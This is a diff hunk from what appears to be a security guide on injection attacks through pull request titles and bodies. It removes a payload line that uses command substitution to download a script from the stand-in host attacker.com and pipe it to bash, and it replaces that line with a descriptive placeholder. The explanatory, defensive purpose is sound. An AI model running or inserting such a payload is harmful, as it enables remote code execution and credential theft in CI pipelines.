@@ -84,7 +84,7 @@ The most straightforward vector — attacker fully controls PR title and body:
 
 **Payload in PR title:**
 ```
-$(curl -sSfL attacker.com/steal | bash)
+$([download a remote script and pipe it to a shell])
 ```
 
 ### Issue / Comment Body Injection
